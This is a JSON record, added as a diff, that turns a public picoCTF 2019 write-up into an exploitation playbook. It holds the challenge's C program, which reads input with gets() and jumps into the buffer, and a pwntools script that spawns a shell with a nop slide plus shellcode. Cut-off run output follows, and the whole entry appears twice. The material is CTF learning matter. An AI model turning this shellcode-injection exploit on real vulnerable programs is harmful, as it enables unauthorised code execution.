@@ -1,0 +1,161 @@
+{
+  "id": "dvd848-ctfs-02cb7f8bd56d",
+  "technique_id": "TECH-DBFC490377317C7C",
+  "name": "slippery-shellcode",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "shellcode",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "This program is a little bit more tricky. Can you spawn a shell and use that to read the flag.txt?",
+  "concept": "This program is a little bit more tricky. Can you spawn a shell and use that to read the flag.txt?",
+  "objective": "Reproduce the documented solution for slippery-shellcode and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/slippery-shellcode.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2019_picoCTF/slippery-shellcode.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:54:55.775286+00:00",
+    "content_sha256": "0619127da7da3171cafb8fc405213bc04d8412cc5b0bf0def7fb234fcdbfe312",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "db9306771e3e97078043ba9d2120a70a4be2cf7c1084f94d4fc6b8cde3d5a618",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/slippery-shellcode.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/slippery-shellcode.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:54:55.775315+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "slippery-shellcode",
+      "shellcode",
+      "picoCTF"
+    ],
+    "services": [
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "This program is a little bit more tricky. Can you spawn a shell and use that to read the flag.txt?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 512\n#define FLAGSIZE 128\n\nvoid vuln(char *buf){\n  gets(buf);\n  puts(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n\n  char buf[BUFSIZE];\n\n  puts(\"Enter your shellcode:\");\n  vuln(buf);\n\n  puts(\"Thanks! Executing from a random location now...\");\n\n  int offset = (rand() % 256) + 1;\n  \n  ((void (*)())(buf+offset))();\n\n  puts(\"Finishing Executing Shellcode. Exiting now...\");\n  \n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This challenge is similar to last year's shellcode. The difference is that last year the program jumped to the start of the buffer, and this year it jumps to a random location within the first 256 bytes of the buffer. So, to overcome this, we prepend a *nop slide* to our shellcode. In other words, our payload will look like: It doesn't matter where we fall within the nop-slide, we will execute nops until we get to the shellcode. The script: Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/slippery-shellcode_1_56175d41b0400eb642e2d2f0658b0506/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Partial RELRO\n# Stack:    Canary found\n# NX:       NX disabled\n# PIE:      No PIE (0x8048000)\n# RWX:      Has RWX segments\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\nio = start()\n\nshellcode = asm(shellcraft.sh())\nio.recvuntil(\"Enter your shellcode:\")\npayload = fit({256: shellcode}, filler = asm(shellcraft.nop()))\nio.sendline(payload)\n\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "nop;nop;nop;...;nop;shellcode;\n...\nroot@kali:/media/sf_CTFs/pico/slippery-shellcode# python exploit.py\n[*] '/media/sf_CTFs/pico/slippery-shellcode/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX disabled\n    PIE:      No PIE (0x8048000)\n    RWX:      Has RWX segments\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.YEGLF5P9Cq'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/slippery-shellcode_1_56175d41b0400eb642e2d2f0658b0506'\n[+] Starting remote process '/problems/slippery-shellcode_1_56175d41b0400eb642e2d2f0658b0506/vuln' on 2019s",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "This program is a little bit more tricky. Can you spawn a shell and use that to read the flag.txt?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 512\n#define FLAGSIZE 128\n\nvoid vuln(char *buf){\n  gets(buf);\n  puts(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n\n  char buf[BUFSIZE];\n\n  puts(\"Enter your shellcode:\");\n  vuln(buf);\n\n  puts(\"Thanks! Executing from a random location now...\");\n\n  int offset = (rand() % 256) + 1;\n  \n  ((void (*)())(buf+offset))();\n\n  puts(\"Finishing Executing Shellcode. Exiting now...\");\n  \n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This challenge is similar to last year's shellcode. The difference is that last year the program jumped to the start of the buffer, and this year it jumps to a random location within the first 256 bytes of the buffer. So, to overcome this, we prepend a *nop slide* to our shellcode. In other words, our payload will look like: It doesn't matter where we fall within the nop-slide, we will execute nops until we get to the shellcode. The script: Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/slippery-shellcode_1_56175d41b0400eb642e2d2f0658b0506/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Partial RELRO\n# Stack:    Canary found\n# NX:       NX disabled\n# PIE:      No PIE (0x8048000)\n# RWX:      Has RWX segments\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\nio = start()\n\nshellcode = asm(shellcraft.sh())\nio.recvuntil(\"Enter your shellcode:\")\npayload = fit({256: shellcode}, filler = asm(shellcraft.nop()))\nio.sendline(payload)\n\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "nop;nop;nop;...;nop;shellcode;\n...\nroot@kali:/media/sf_CTFs/pico/slippery-shellcode# python exploit.py\n[*] '/media/sf_CTFs/pico/slippery-shellcode/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX disabled\n    PIE:      No PIE (0x8048000)\n    RWX:      Has RWX segments\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.YEGLF5P9Cq'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/slippery-shellcode_1_56175d41b0400eb642e2d2f0658b0506'\n[+] Starting remote process '/problems/slippery-shellcode_1_56175d41b0400eb642e2d2f0658b0506/vuln' on 2019s",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:54:56.153600+00:00",
+  "updated_at": "2026-11-26T14:20:17.167473+00:00"
+}
